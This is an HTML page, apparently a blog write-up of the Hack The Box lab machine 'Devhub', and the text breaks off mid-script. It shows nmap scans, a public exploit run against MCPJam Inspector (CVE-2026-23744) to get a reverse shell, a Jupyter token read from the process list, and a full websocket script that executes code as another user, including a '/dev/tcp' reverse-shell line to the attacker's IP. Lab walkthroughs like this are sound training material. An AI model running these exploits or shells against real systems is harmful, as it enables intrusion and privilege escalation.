@@ -1,0 +1,957 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta http-equiv="X-UA-Compatible" content="ie=edge">
+  <title>Hack The Box :: Devhub Writeup &mdash; Hackthekat</title>
+  <meta name="description" content="HTB Devhub machine writeup by Hackthekat">
+  <link href="https://cdnjs.cloudflare.com/ajax/libs/flag-icon-css/3.5.0/css/flag-icon.min.css" rel="stylesheet" type="text/css">
+  <link rel="stylesheet" href="/main.css">
+  <link rel="icon" type="image/png" href="/favicon.ico">
+  <style>
+    /* ===== HTB WRITEUP PAGE ===== */
+    :root {
+      --htb-green: #9fef00;
+      --htb-green-soft: rgba(159,239,0,0.1);
+      --htb-bg: #0a0e14;
+      --htb-card: #11161d;
+      --htb-card-hover: #161c24;
+      --htb-border: #1f2832;
+      --htb-text: #c9d1d9;
+      --htb-muted: #6b7785;
+      --htb-easy: #9fef00;
+      --htb-medium: #ffaf00;
+      --htb-hard: #ff3838;
+      --htb-insane: #b372ff;
+      --htb-code-bg: #0d1117;
+    }
+
+    *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+    body {
+      background: var(--htb-bg);
+      color: var(--htb-text);
+      font-family: 'Inter', 'Segoe UI', system-ui, -apple-system, sans-serif;
+      font-size: 16px;
+      line-height: 1.7;
+      min-height: 100vh;
+    }
+
+    a { color: var(--htb-green); text-decoration: none; }
+    a:hover { text-decoration: underline; }
+
+    /* ===== TOP NAV ===== */
+    .writeup-nav {
+      position: sticky;
+      top: 0;
+      z-index: 100;
+      background: rgba(10,14,20,0.95);
+      backdrop-filter: blur(10px);
+      border-bottom: 1px solid var(--htb-border);
+      padding: 0.9rem 2rem;
+      display: flex;
+      align-items: center;
+      gap: 1rem;
+    }
+    .writeup-nav .logo {
+      font-family: 'Monaco','Menlo','Courier New',monospace;
+      color: var(--htb-green);
+      font-size: 1.05rem;
+      font-weight: 700;
+      letter-spacing: 1px;
+    }
+    .writeup-nav .logo span { color: #fff; }
+    .nav-sep { color: var(--htb-muted); margin: 0 0.2rem; }
+    .nav-breadcrumb { color: var(--htb-muted); font-size: 0.9rem; }
+    .nav-breadcrumb a { color: var(--htb-muted); }
+    .nav-breadcrumb a:hover { color: var(--htb-green); }
+
+    /* ===== HERO ===== */
+    .writeup-hero {
+      position: relative;
+      background: radial-gradient(ellipse at top, rgba(159,239,0,0.07), transparent 55%),
+                  linear-gradient(180deg, #0a0e14 0%, #0a0e14 100%);
+      padding: 4.5rem 2rem 3.5rem;
+      border-bottom: 1px solid var(--htb-border);
+      overflow: hidden;
+    }
+    .writeup-hero::before {
+      content: '';
+      position: absolute;
+      inset: 0;
+      background-image:
+        linear-gradient(rgba(159,239,0,0.025) 1px, transparent 1px),
+        linear-gradient(90deg, rgba(159,239,0,0.025) 1px, transparent 1px);
+      background-size: 40px 40px;
+      pointer-events: none;
+      mask-image: radial-gradient(ellipse at center, black 30%, transparent 75%);
+      -webkit-mask-image: radial-gradient(ellipse at center, black 30%, transparent 75%);
+    }
+    .writeup-hero-inner {
+      position: relative;
+      z-index: 1;
+      max-width: 860px;
+      margin: 0 auto;
+      text-align: center;
+    }
+    .writeup-hero-prompt {
+      font-family: 'Monaco','Menlo','Courier New',monospace;
+      color: var(--htb-green);
+      font-size: 0.9rem;
+      margin-bottom: 1.2rem;
+      opacity: 0.8;
+    }
+    .writeup-hero-prompt::before { content: '> '; }
+    .writeup-hero h1 {
+      font-size: 3.5rem;
+      font-weight: 700;
+      color: #fff;
+      letter-spacing: -1.5px;
+      line-height: 1.1;
+      margin-bottom: 1.2rem;
+    }
+    .writeup-hero h1 .accent { color: var(--htb-green); }
+    .writeup-badges {
+      display: flex;
+      justify-content: center;
+      gap: 0.6rem;
+      flex-wrap: wrap;
+      margin-bottom: 1.5rem;
+    }
+    .htb-badge {
+      font-size: 0.72rem;
+      padding: 0.25rem 0.75rem;
+      border-radius: 4px;
+      font-weight: 700;
+      text-transform: uppercase;
+      letter-spacing: 0.8px;
+      font-family: 'Monaco','Menlo',monospace;
+    }
+    .os-linux { background: rgba(159,239,0,0.12); color: var(--htb-green); border: 1px solid rgba(159,239,0,0.35); }
+    .os-windows { background: rgba(0,153,255,0.12); color: #0099ff; border: 1px solid rgba(0,153,255,0.35); }
+    .diff-easy { background: rgba(159,239,0,0.12); color: var(--htb-easy); border: 1px solid rgba(159,239,0,0.35); }
+    .diff-medium { background: rgba(255,175,0,0.12); color: var(--htb-medium); border: 1px solid rgba(255,175,0,0.35); }
+    .diff-hard { background: rgba(255,56,56,0.12); color: var(--htb-hard); border: 1px solid rgba(255,56,56,0.35); }
+    .diff-insane { background: rgba(179,114,255,0.12); color: var(--htb-insane); border: 1px solid rgba(179,114,255,0.35); }
+    .writeup-hero-tagline {
+      color: var(--htb-muted);
+      font-size: 0.95rem;
+      font-family: 'Monaco','Menlo',monospace;
+    }
+
+    /* ===== LAYOUT ===== */
+    .writeup-layout {
+      max-width: 860px;
+      margin: 0 auto;
+      padding: 3rem 2rem 5rem;
+    }
+
+    /* ===== MACHINE INFO CARD ===== */
+    .machine-info-card {
+      background: var(--htb-card);
+      border: 1px solid var(--htb-border);
+      border-radius: 8px;
+      padding: 0.5rem 1.5rem;
+      margin-bottom: 2.5rem;
+    }
+    .machine-info-card table { width: 100%; border-collapse: collapse; }
+    .machine-info-card td {
+      padding: 0.7rem 0.5rem;
+      border-bottom: 1px solid var(--htb-border);
+      font-size: 0.9rem;
+    }
+    .machine-info-card tr:last-child td { border-bottom: none; }
+    .machine-info-card td:first-child {
+      color: var(--htb-muted);
+      font-family: 'Monaco','Menlo',monospace;
+      text-transform: uppercase;
+      font-size: 0.78rem;
+      letter-spacing: 0.5px;
+      width: 180px;
+    }
+    .machine-info-card td:last-child { color: #e6edf3; font-weight: 600; }
+
+    /* ===== CONTENT TYPOGRAPHY ===== */
+    .writeup-body p {
+      color: var(--htb-text);
+      margin: 1rem 0;
+      line-height: 1.75;
+    }
+    .writeup-body code {
+      background: var(--htb-green-soft);
+      color: var(--htb-green);
+      padding: 0.1rem 0.4rem;
+      border-radius: 4px;
+      font-family: 'Monaco','Menlo','Courier New',monospace;
+      font-size: 0.85em;
+    }
+    .writeup-body .code-block code { background: none; color: #e6edf3; padding: 0; }
+    .writeup-list { margin: 1rem 0 1rem 1.5rem; }
+    .writeup-list li { margin: 0.4rem 0; }
+    .writeup-body h2.writeup-section-title {
+      font-size: 1.75rem;
+      font-weight: 700;
+      color: #fff;
+      margin: 3rem 0 1rem;
+      padding-bottom: 0.6rem;
+      border-bottom: 1px solid var(--htb-border);
+      letter-spacing: -0.3px;
+    }
+    .writeup-body h2.writeup-section-title::before {
+      content: '# ';
+      color: var(--htb-green);
+      font-family: 'Monaco','Menlo',monospace;
+      font-size: 1.1rem;
+    }
+    .writeup-body h3.writeup-sub-title {
+      font-size: 1.2rem;
+      font-weight: 600;
+      color: #e6edf3;
+      margin: 2rem 0 0.75rem;
+    }
+    .writeup-body h3.writeup-sub-title::before {
+      content: '## ';
+      color: var(--htb-green);
+      font-family: 'Monaco','Menlo',monospace;
+      font-size: 0.85rem;
+      opacity: 0.7;
+    }
+    .writeup-body h4.writeup-step-title {
+      font-size: 1rem;
+      font-weight: 600;
+      color: var(--htb-green);
+      margin: 1.5rem 0 0.5rem;
+      font-family: 'Monaco','Menlo',monospace;
+      letter-spacing: 0.3px;
+    }
+    .writeup-body h4.writeup-step-title::before { content: '\2192 '; opacity: 0.7; }
+
+    /* ===== CODE BLOCKS ===== */
+    .code-block {
+      background: var(--htb-code-bg);
+      border: 1px solid var(--htb-border);
+      border-radius: 8px;
+      margin: 1.2rem 0;
+      overflow: hidden;
+      position: relative;
+    }
+    .code-block::before {
+      content: '';
+      display: block;
+      height: 3px;
+      background: linear-gradient(90deg, var(--htb-green), transparent);
+    }
+    .code-block pre {
+      padding: 1.2rem 1.5rem;
+      overflow-x: auto;
+      margin: 0;
+    }
+    .code-block pre code {
+      font-family: 'Monaco','Menlo','Courier New',monospace;
+      font-size: 0.82rem;
+      color: #e6edf3;
+      line-height: 1.6;
+      white-space: pre;
+    }
+
+    /* ===== TABLE ===== */
+    .table-wrap { overflow-x: auto; margin: 1.5rem 0; }
+    .info-table {
+      width: 100%;
+      border-collapse: collapse;
+      background: var(--htb-card);
+      border: 1px solid var(--htb-border);
+      border-radius: 8px;
+      overflow: hidden;
+      font-size: 0.86rem;
+    }
+    .info-table th {
+      background: rgba(159,239,0,0.06);
+      color: var(--htb-green);
+      text-align: left;
+      padding: 0.75rem 1rem;
+      font-family: 'Monaco','Menlo',monospace;
+      font-size: 0.78rem;
+      text-transform: uppercase;
+      letter-spacing: 0.5px;
+      border-bottom: 1px solid var(--htb-border);
+    }
+    .info-table td {
+      padding: 0.75rem 1rem;
+      border-bottom: 1px solid var(--htb-border);
+      vertical-align: top;
+      color: var(--htb-text);
+    }
+    .info-table tr:last-child td { border-bottom: none; }
+
+    /* ===== SCREENSHOTS ===== */
+    .screenshot-wrap {
+      margin: 1.5rem 0;
+      background: var(--htb-card);
+      border: 1px solid var(--htb-border);
+      border-radius: 8px;
+      overflow: hidden;
+    }
+    .screenshot-wrap img {
+      width: 100%;
+      height: auto;
+      display: block;
+    }
+    .img-caption {
+      display: block;
+      padding: 0.5rem 1rem;
+      font-size: 0.8rem;
+      color: var(--htb-muted);
+      font-style: italic;
+      border-top: 1px solid var(--htb-border);
+    }
+
+    /* ===== FLAG BOXES ===== */
+    .flag-box {
+      background: rgba(159,239,0,0.06);
+      border: 1px solid rgba(159,239,0,0.3);
+      border-left: 4px solid var(--htb-green);
+      border-radius: 8px;
+      padding: 1rem 1.5rem;
+      margin: 1.5rem 0;
+      display: flex;
+      align-items: center;
+      gap: 1rem;
+      flex-wrap: wrap;
+    }
+    .flag-box .flag-label {
+      color: var(--htb-green);
+      font-family: 'Monaco','Menlo',monospace;
+      font-weight: 700;
+      text-transform: uppercase;
+      font-size: 0.8rem;
+      letter-spacing: 0.8px;
+    }
+    .flag-box .flag-value {
+      color: #e6edf3;
+      font-family: 'Monaco','Menlo','Courier New',monospace;
+      font-size: 0.95rem;
+      word-break: break-all;
+    }
+
+    /* ===== ROOTED BOX ===== */
+    .rooted-box {
+      background: linear-gradient(90deg, rgba(159,239,0,0.12), rgba(159,239,0,0.02));
+      border: 1px solid rgba(159,239,0,0.4);
+      border-radius: 8px;
+      padding: 1.1rem 1.5rem;
+      margin: 2.5rem 0 1.5rem;
+      text-align: center;
+      color: var(--htb-green);
+      font-family: 'Monaco','Menlo',monospace;
+      font-weight: 700;
+      font-size: 1.1rem;
+      letter-spacing: 0.5px;
+    }
+
+    /* ===== FOOTER ===== */
+    .writeup-footer {
+      border-top: 1px solid var(--htb-border);
+      padding: 2rem;
+      text-align: center;
+      color: var(--htb-muted);
+      font-size: 0.85rem;
+      font-family: 'Monaco','Menlo',monospace;
+    }
+
+    @media (max-width: 600px) {
+      .writeup-hero h1 { font-size: 2.3rem; }
+      .machine-info-card td:first-child { width: auto; }
+    }
+  </style>
+</head>
+<body>
+  <nav class="writeup-nav">
+    <span class="logo">kat<span>security</span></span>
+    <span class="nav-breadcrumb">
+      <a href="/">home</a><span class="nav-sep">/</span><a href="/writeups">writeups</a><span class="nav-sep">/</span>devhub
+    </span>
+  </nav>
+
+  <header class="writeup-hero">
+    <div class="writeup-hero-inner">
+      <div class="writeup-hero-prompt">cat Writeup Devhub.md</div>
+      <h1>Hack The Box: <span class="accent">Devhub</span></h1>
+      <div class="writeup-badges">
+        <span class="htb-badge os-linux">Linux</span>
+        <span class="htb-badge diff-medium">Medium</span>
+      </div>
+      <div class="writeup-hero-tagline">MCPJam Inspector RCE &rarr; Jupyter token &rarr; websocket code exec &rarr; OPSMCP admin dump &rarr; root SSH key</div>
+    </div>
+  </header>
+
+  <main class="writeup-layout">
+    <div class="machine-info-card">
+      <table>
+        <tr><td>Machine</td><td>Devhub</td></tr>
+        <tr><td>Difficulty</td><td>Medium</td></tr>
+        <tr><td>OS</td><td>Linux</td></tr>
+      </table>
+    </div>
+
+    <article class="writeup-body">
+        <h2 class="writeup-section-title">Machine Overview</h2>
+        <p>Devhub is a Medium difficulty Linux machine running an internal development platform with multiple services. The attack starts with three open ports: SSH, an Nginx web server on port 80, and an MCPJam Inspector on port 6274. The MCPJam Inspector runs version 1.4.2 which is vulnerable to <strong>CVE-2026-23744</strong> (RCE), giving a shell as <strong>mcp-dev</strong>. From there, I find an internal Jupyter Lab instance on port 8888 with its authentication token exposed in the process list. I use the Jupyter kernel's websocket interface to execute code as the <strong>analyst</strong> user. As analyst, I find an internal Flask-based operations server (OPSMCP) on port 5000 with hidden admin tools , including one that dumps the root SSH private key. I use that key to SSH in as root.</p>
+        <h2 class="writeup-section-title">Initial Enumeration</h2>
+        <h3 class="writeup-sub-title">Port Scanning</h3>
+        <p>I start with a full port scan to see what's exposed on the target. This is always the first step to get an overview of the attack surface.</p>
+        <div class="code-block"><pre><code>┌─[eu-dedivip-2]─[10.10.15.105]─[hackthekat123@htb-sevjw5nf7o]─[~]
+└──╼ [★]$ nmap -p- 10.129.61.194
+Starting Nmap 7.95 ( https://nmap.org ) at 2026-08-26 02:57 EDT
+Nmap scan report for 10.129.61.194
+Host is up (0.0080s latency).
+Not shown: 65532 filtered tcp ports (no-response)
+PORT     STATE SERVICE
+22/tcp   open  ssh
+80/tcp   open  http
+6274/tcp open  unknown</code></pre></div>
+        <p>Three ports come back. SSH on 22 and HTTP on 80 are standard. Port 6274 is running an unknown service that I need to investigate further.</p>
+        <p>I follow up with a detailed service-version scan on the three ports to fingerprint exactly what's running.</p>
+        <div class="code-block"><pre><code>┌─[eu-dedivip-2]─[10.10.15.105]─[hackthekat123@htb-sevjw5nf7o]─[~]
+└──╼ [★]$ nmap -p22,80,6274 -sCV 10.129.61.194
+Starting Nmap 7.95 ( https://nmap.org ) at 2026-08-26 02:59 EDT
+Nmap scan report for devhub.htb (10.129.61.194)
+Host is up (0.0077s latency).
+
+PORT     STATE SERVICE VERSION
+22/tcp   open  ssh     OpenSSH 8.9p1 Ubuntu 3ubuntu0.15 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey: 
+|   256 35:78:2e:79:0d:87:13:05:2f:53:8e:e7:3c:55:b6:4c (ECDSA)
+|_  256 dd:56:8e:bc:da:b8:38:3e:9a:cd:0b:74:ee:53:85:f8 (ED25519)
+80/tcp   open  http    nginx 1.18.0 (Ubuntu)
+|_http-server-header: nginx/1.18.0 (Ubuntu)
+|_http-title: DevHub - Internal Development Platform
+6274/tcp open  unknown
+| fingerprint-strings: 
+|   DNSStatusRequestTCP, DNSVersionBindReqTCP, Help, RPCCheck, SSLSessionReq: 
+|     HTTP/1.1 400 Bad Request
+|     Connection: close
+|   GetRequest: 
+|     HTTP/1.1 200 OK
+|     access-control-allow-credentials: true
+|     content-length: 466
+|     content-type: text/html; charset=utf-8
+|     vary: Origin
+|     Date: Wed, 26 Aug 2026 06:59:47 GMT
+|     Connection: close
+|     &lt;!doctype html&gt;
+|     &lt;html lang="en"&gt;
+|     &lt;head&gt;
+|     &lt;meta charset="UTF-8" /&gt;
+|     &lt;link rel="icon" type="image/svg+xml" href="/mcp_jam.svg" /&gt;
+|     &lt;meta name="viewport" content="width=device-width, initial-scale=1.0" /&gt;
+|     &lt;title&gt;MCPJam Inspector&lt;/title&gt;
+|     &lt;script type="module" crossorigin src="/assets/index-DRYhT9Xb.js"&gt;&lt;/script&gt;
+|     &lt;link rel="stylesheet" crossorigin href="/assets/index-XvFRNbCs.css"&gt;
+|     &lt;/head&gt;
+|     &lt;body&gt;
+|     &lt;div id="root"&gt;&lt;/div&gt;
+|     &lt;/body&gt;
+|     &lt;/html&gt;
+|   HTTPOptions, RTSPRequest: 
+|     HTTP/1.1 204 No Content
+|     access-control-allow-credentials: true
+|     access-control-allow-methods: GET,HEAD,PUT,POST,DELETE,PATCH
+|     vary: Origin
+|     content-type: text/plain; charset=UTF-8
+|     Date: Wed, 26 Aug 2026 06:59:47 GMT
+|_    Connection: close
+1 service unrecognized despite returning data. If you know the service/version, please submit the following fingerprint at https://nmap.org/cgi-bin/submit.cgi?new-service :
+SF-Port6274-TCP:V=7.95%I=7%D=8/26%Time=6A8E8EE3%P=x86_64-pc-linux-gnu%r(Ge
+SF:tRequest,290,"HTTP/1\.1\x20200\x20OK\r\naccess-control-allow-credential
+SF:s:\x20true\r\ncontent-length:\x20466\r\ncontent-type:\x20text/html;\x20
+SF:charset=utf-8\r\nvary:\x20Origin\r\nDate:\x20Wed,\x2026\x20Aug\x202026\
+SF:x2006:59:47\x20GMT\r\nConnection:\x20close\r\n\r\n&lt;!doctype\x20html&gt;\n&lt;
+SF:html\x20lang=\"en\"&gt;\n\x20\x20&lt;head&gt;\n\x20\x20\x20\x20&lt;meta\x20charset=
+SF:\"UTF-8\"\x20/&gt;\n\x20\x20\x20\x20&lt;link\x20rel=\"icon\"\x20type=\"image/
+SF:svg\+xml\"\x20href=\"/mcp_jam\.svg\"\x20/&gt;\n\x20\x20\x20\x20&lt;meta\x20na
+SF:me=\"viewport\"\x20content=\"width=device-width,\x20initial-scale=1\.0\
+SF:"\x20/&gt;\n\x20\x20\x20\x20&lt;title&gt;MCPJam\x20Inspector&lt;/title&gt;\n\x20\x20\x
+SF:20\x20&lt;script\x20type=\"module\"\x20crossorigin\x20src=\"/assets/index-
+SF:DRYhT9Xb\.js\"&gt;&lt;/script&gt;\n\x20\x20\x20\x20&lt;link\x20rel=\"stylesheet\"\x
+SF:20crossorigin\x20href=\"/assets/index-XvFRNbCs\.css\"&gt;\n\x20\x20&lt;/head&gt;
+SF:\n\x20\x20&lt;body&gt;\n\x20\x20\x20\x20&lt;div\x20id=\"root\"&gt;&lt;/div&gt;\n\x20\x20&lt;
+SF:/body&gt;\n&lt;/html&gt;\n")%r(HTTPOptions,F0,"HTTP/1\.1\x20204\x20No\x20Content
+SF:\r\naccess-control-allow-credentials:\x20true\r\naccess-control-allow-m
+SF:ethods:\x20GET,HEAD,PUT,POST,DELETE,PATCH\r\nvary:\x20Origin\r\ncontent
+SF:-type:\x20text/plain;\x20charset=UTF-8\r\nDate:\x20Wed,\x2026\x20Aug\x2
+SF:02026\x2006:59:47\x20GMT\r\nConnection:\x20close\r\n\r\n")%r(RTSPReques
+SF:t,F0,"HTTP/1\.1\x20204\x20No\x20Content\r\naccess-control-allow-credent
+SF:ials:\x20true\r\naccess-control-allow-methods:\x20GET,HEAD,PUT,POST,DEL
+SF:ETE,PATCH\r\nvary:\x20Origin\r\ncontent-type:\x20text/plain;\x20charset
+SF:=UTF-8\r\nDate:\x20Wed,\x2026\x20Aug\x202026\x2006:59:47\x20GMT\r\nConn
+SF:ection:\x20close\r\n\r\n")%r(RPCCheck,2F,"HTTP/1\.1\x20400\x20Bad\x20Re
+SF:quest\r\nConnection:\x20close\r\n\r\n")%r(DNSVersionBindReqTCP,2F,"HTTP
+SF:/1\.1\x20400\x20Bad\x20Request\r\nConnection:\x20close\r\n\r\n")%r(DNSS
+SF:tatusRequestTCP,2F,"HTTP/1\.1\x20400\x20Bad\x20Request\r\nConnection:\x
+SF:20close\r\n\r\n")%r(Help,2F,"HTTP/1\.1\x20400\x20Bad\x20Request\r\nConn
+SF:ection:\x20close\r\n\r\n")%r(SSLSessionReq,2F,"HTTP/1\.1\x20400\x20Bad\
+SF:x20Request\r\nConnection:\x20close\r\n\r\n");
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel</code></pre></div>
+        <p>The SSH version tells me this is an Ubuntu system. Nginx on port 80 serves a page titled "DevHub - Internal Development Platform". Port 6274 is running something called <strong>MCPJam Inspector</strong>, the HTML response includes a title tag and references to JavaScript and CSS assets, so it's a web application.</p>
+        <h3 class="writeup-sub-title">Web Application Reconnaissance</h3>
+        <p>I browse both web interfaces to understand what I'm dealing with.</p>
+        <p><strong>Port 80 (DevHub)</strong> shows a landing page that references three internal services:</p>
+        <ul class="writeup-list">
+          <li>An MCP Inspector running on port 6274</li>
+          <li>An internal-only Jupyter-based analytics dashboard</li>
+          <li>An internal Git server for version control</li>
+        </ul>
+        <p>This is useful context , it tells me there are more services running internally that aren't directly exposed. The Jupyter dashboard and Git server might become relevant once I get a foothold.</p>
+        <p><strong>Port 6274 (MCPJam Inspector)</strong> is a web interface but there's not much I can do with it directly through the browser. Looking at the settings, I can see the MCPJam server is running <strong>version 1.4.2</strong>. This version number is the key piece of information I need.</p>
+        <h2 class="writeup-section-title">Foothold: CVE-2026-23744 (MCPJam Inspector RCE)</h2>
+        <p>Now that I know the exact version, I search for known vulnerabilities. I find <a href="https://github.com/SrGinebras/CVE-2026-23744-RCE-for-MCPjam-inspector-v1.4.2/tree/main" target="_blank" rel="noopener">CVE-2026-23744-RCE-for-MCPjam-inspector-v1.4.2</a> a Remote Code Execution vulnerability specifically affecting MCPJam Inspector version 1.4.2. There's a public exploit available on GitHub.</p>
+        <p>The exploit works by sending a specially crafted request to the MCPJam Inspector that triggers command execution on the server. I use it to spawn a reverse shell back to my machine.</p>
+        <div class="code-block"><pre><code>┌─[eu-dedivip-2]─[10.10.15.105]─[hackthekat123@htb-sevjw5nf7o]─[~/CVE-2026-23744-RCE-for-MCPjam-inspector-v1.4.2]
+└──╼ [★]$ python3 CVE-2026-23744.py -u http://devhub.htb:6274 -i 10.10.15.105 -p 4444
+[*] Targeting http://devhub.htb:6274
+[*] Reverse shell to 10.10.15.105:4444
+[*] Check: nc -lvnp 4444
+[+] Status: 500
+[+] Response: {"success":false,"error":"Connection failed for server exploit: MCP error -32001: Request timed out","details":"MCP error -32001: Request timed out"}</code></pre></div>
+        <p>The server returns a 500 error with a timeout message, but that's expected , the reverse shell payload runs asynchronously, so the HTTP response times out while the shell connection is being established in the background. On my listener:</p>
+        <div class="code-block"><pre><code>┌─[eu-dedivip-2]─[10.10.15.105]─[hackthekat123@htb-sevjw5nf7o]─[~]
+└──╼ [★]$ nc -lvnp 4444
+Listening on 0.0.0.0 4444
+Connection received on 10.129.61.194 56100
+bash: cannot set terminal process group (1080): Inappropriate ioctl for device
+bash: no job control in this shell
+mcp-dev@devhub:/opt/mcpjam/node_modules/@mcpjam/inspector$</code></pre></div>
+        <p>I'm now on the machine as <strong>mcp-dev</strong>. This user runs the MCPJam Inspector service.</p>
+        <h2 class="writeup-section-title">Lateral Movement: mcp-dev to analyst</h2>
+        <h3 class="writeup-sub-title">Discovering the Jupyter Token</h3>
+        <p>One of the first things I always do after getting a shell is check the running processes. This often reveals credentials, tokens, or internal services that aren't visible from outside.</p>
+        <div class="code-block"><pre><code>mcp-dev@devhub:/opt/mcpjam/node_modules/react$ ps auxww
+ps auxww
+USER         PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND
+analyst     1079  0.0  2.4 182524 96592 ?        Ss   06:55   0:05 /home/analyst/jupyter-env/bin/python3 /home/analyst/jupyter-env/bin/jupyter-lab --ip=127.0.0.1 --port=8888 --no-browser --notebook-dir=/home/analyst/notebooks --ServerApp.token=a7f3b2c9d8e1f4a5b6c7d8e9f0a1b2c3d4e5f6a7 --ServerApp.password= --ServerApp.allow_origin= --ServerApp.disable_check_xsrf=False</code></pre></div>
+        <p>The full process command line reveals the <strong>Jupyter Lab authentication token</strong> in plaintext: <code>a7f3b2c9d8e1f4a5b6c7d8e9f0a1b2c3d4e5f6a7</code>. This is a common misconfiguration , passing tokens as command-line arguments means any user on the system can read them from /proc or ps output. The service is bound to 127.0.0.1:8888, so it's only accessible locally, but since I already have a shell on the machine, that's not a problem.</p>
+        <h3 class="writeup-sub-title">Exploring Jupyter Contents</h3>
+        <p>I use the token to query the Jupyter API and see what notebooks are available.</p>
+        <div class="code-block"><pre><code>mcp-dev@devhub:/opt/mcpjam/node_modules/react$ curl -s "http://127.0.0.1:8888/api/contents?token=a7f3b2c9d8e1f4a5b6c7d8e9f0a1b2c3d4e5f6a7"
+&lt;nts?token=a7f3b2c9d8e1f4a5b6c7d8e9f0a1b2c3d4e5f6a7"
+{"name": "", "path": "", "last_modified": "2026-05-26T08:42:22.462480Z", "created": "2026-05-26T08:42:22.462480Z", "content": [{"name": "quarterly_analysis.ipynb", "path": "quarterly_analysis.ipynb", "last_modified": "2026-01-22T15:06:49.961594Z", "created": "2026-05-26T08:42:21.153593Z", "content": null, "format": null, "mimetype": null, "size": 556, "writable": true, "hash": null, "hash_algorithm": null, "type": "notebook"}], "format": "json", "mimetype": null, "size": null, "writable": true, "hash": null, "hash_algorithm": null, "type": "directory"}</code></pre></div>
+        <p>There's one notebook , quarterly_analysis.ipynb. I check its contents but it's just a placeholder with some commented-out pandas imports. Not useful directly, but the important thing is that there's a running Jupyter kernel that I can execute code through.</p>
+        <h3 class="writeup-sub-title">Code Execution via Jupyter Websocket</h3>
+        <p>Jupyter kernels communicate over websockets. To execute code as the <strong>analyst</strong> user (who owns the Jupyter process), I need to connect to the kernel's websocket channel and send an execute_request message. This is more complex than a simple HTTP request because it requires implementing the Jupyter wire protocol.</p>
+        <p>I write a Python script that:</p>
+        <ul class="writeup-list">
+          <li>Connects to the kernel's websocket endpoint using the token</li>
+          <li>Performs the websocket handshake</li>
+          <li>Sends a properly formatted Jupyter execute_request message</li>
+          <li>Reads back the response</li>
+        </ul>
+        <p>First I grab the user flag to confirm it works:</p>
+        <div class="code-block"><pre><code>mcp-dev@devhub:/opt/mcpjam/node_modules/@mcpjam/inspector$ python3 &lt;&lt; 'EOF'
+import socket, json, uuid, struct, base64, time
+
+TOKEN = 'a7f3b2c9d8e1f4a5b6c7d8e9f0a1b2c3d4e5f6a7'
+KID = 'f605da1b-f5ab-43e7-abfe-fe239cb629c3'
+CODE = 'import subprocess; print(subprocess.check_output(["cat /home/analyst/user.txt"], shell=True, text=True))'
+
+key = base64.b64encode(b'jupyter-pwn-1234').decode()
+s = socket.socket()
+s.connect(('127.0.0.1', 8888))
+s.send((
+    f"GET /api/kernels/{KID}/channels?token={TOKEN} HTTP/1.1\r\n"
+    f"Host: 127.0.0.1:8888\r\n"
+    f"Upgrade: websocket\r\nConnection: Upgrade\r\n"
+    f"Sec-WebSocket-Key: {key}\r\nSec-WebSocket-Version: 13\r\n\r\n"
+).encode())
+
+resp = b''
+while b'\r\n\r\n' not in resp:
+    resp += s.recv(1024)
+print("Handshake:", resp.split(b'\r\n')[0].decode())
+
+msg = json.dumps({
+    'header': {'msg_id': str(uuid.uuid4()), 'msg_type': 'execute_request',
+               'username': '', 'session': str(uuid.uuid4()), 'version': '5.0'},
+    'parent_header': {}, 'metadata': {}, 'channel': 'shell',
+    'content': {'code': CODE, 'silent': False, 'store_history': False,
+                'user_expressions': {}, 'allow_stdin': False}
+}).encode()
+
+mask = b'\x01\x02\x03\x04'
+payload = bytes(b ^ mask[i % 4] for i, b in enumerate(msg))
+length = len(msg)
+if length &lt;= 125:
+    frame = bytes([0x81, 0x80 | length]) + mask + payload
+else:
+    frame = bytes([0x81, 0xFE]) + struct.pack('&gt;H', length) + mask + payload
+
+s.send(frame)
+
+s.settimeout(5)
+for _ in range(20):
+    try:
+        header = s.recv(2)
+        if not header: break
+        length = header[1] &amp; 0x7f
+        if length == 126:
+            length = struct.unpack('&gt;H', s.recv(2))[0]
+        data = b''
+        while len(data) &lt; length:
+            data += s.recv(length - len(data))
+        msg_recv = json.loads(data)
+        mtype = msg_recv.get('msg_type', '')
+        if mtype == 'stream':
+            print("OUTPUT:", msg_recv['content']['text']); break
+        elif mtype == 'error':
+            print("ERROR:", msg_recv['content']['evalue']); break
+    except socket.timeout:
+        break
+s.close()
+EOF</code></pre></div>
+        <div class="code-block"><pre><code>Handshake: HTTP/1.1 101 Switching Protocols
+OUTPUT: 29c737bee67e2eae5d7f43c10052251d</code></pre></div>
+        <div class="flag-box">
+          <span class="flag-label">User Flag</span>
+          <span class="flag-value">29c737bee67e2eae5d7f43c10052251d</span>
+        </div>
+        <p>The kernel ID (KID) comes from the Jupyter API , you can list running kernels at <code>/api/kernels?token=...</code>. The websocket handshake returns 101 (Switching Protocols), confirming the connection is established, and the code executes as analyst.</p>
+        <h3 class="writeup-sub-title">Reverse Shell as analyst</h3>
+        <p>Now I modify the code to spawn a reverse shell instead of just reading a file:</p>
+        <div class="code-block"><pre><code>mcp-dev@devhub:/opt/mcpjam/node_modules/@mcpjam/inspector$ python3 &lt;&lt; 'EOF'
+import socket, json, uuid, struct, base64, time
+
+TOKEN = 'a7f3b2c9d8e1f4a5b6c7d8e9f0a1b2c3d4e5f6a7'
+KID = 'f605da1b-f5ab-43e7-abfe-fe239cb629c3'
+CODE = 'import subprocess; print(subprocess.check_output(["bash", "-c", "bash -i &gt;&amp; /dev/tcp/10.10.15.105/9001 0&gt;&amp;1"]))'
+
+key = base64.b64encode(b'jupyter-pwn-1234').decode()
+s = socket.socket()
+s.connect(('127.0.0.1', 8888))
+s.send((
+    f"GET /api/kernels/{KID}/channels?token={TOKEN} HTTP/1.1\r\n"
+    f"Host: 127.0.0.1:8888\r\n"
+    f"Upgrade: websocket\r\nConnection: Upgrade\r\n"
+    f"Sec-WebSocket-Key: {key}\r\nSec-WebSocket-Version: 13\r\n\r\n"
+).encode())
+
+resp = b''
+while b'\r\n\r\n' not in resp:
+    resp += s.recv(1024)
+print("Handshake:", resp.split(b'\r\n')[0].decode())
+
+msg = json.dumps({
+    'header': {'msg_id': str(uuid.uuid4()), 'msg_type': 'execute_request',
+               'username': '', 'session': str(uuid.uuid4()), 'version': '5.0'},
+    'parent_header': {}, 'metadata': {}, 'channel': 'shell',
+    'content': {'code': CODE, 'silent': False, 'store_history': False,
+                'user_expressions': {}, 'allow_stdin': False}
